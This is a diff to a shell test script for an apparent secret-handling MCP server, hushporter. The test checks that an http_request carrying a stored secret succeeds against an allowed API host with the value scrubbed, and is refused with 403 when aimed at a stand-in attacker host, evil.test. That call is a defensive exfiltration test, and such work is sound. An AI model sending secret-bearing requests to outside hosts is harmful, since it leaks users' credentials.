@@ -105,7 +105,7 @@ printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocol
   '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"list_keys","arguments":{}}}' \
   '{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"http_request","arguments":{"key":"PLANT","url":"https://api.example.test/v1/models"}}}' \
   '{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"http_request","arguments":{"key":"PLANT","url":"https://evil.test/x"}}}' |
-  HUSHPORTER_GATE_STATE="$W/state" ../mcp/.build/debug/hushporter-mcp > "$W/mcp.body" 2>&1
+  HUSHPORTER_GATE_STATE="$W/state" HUSHPORTER_TEST_GATE_BIN="$PWD/.build/debug/hushporter-gate" ../mcp/.build/debug/hushporter-mcp > "$W/mcp.body" 2>&1
 grep -q '"id":3' "$W/mcp.body" && grep -q 'HTTP 200' "$W/mcp.body" && grep -q 'secret PLANT' "$W/mcp.body" &&
   echo "ok   mcp http_request 200, reflected value scrubbed" || { echo "FAIL mcp http_request"; fail=1; }
 grep -q 'HTTP 403' "$W/mcp.body" && echo "ok   mcp wrong host 403" || { echo "FAIL mcp wrong host"; fail=1; }
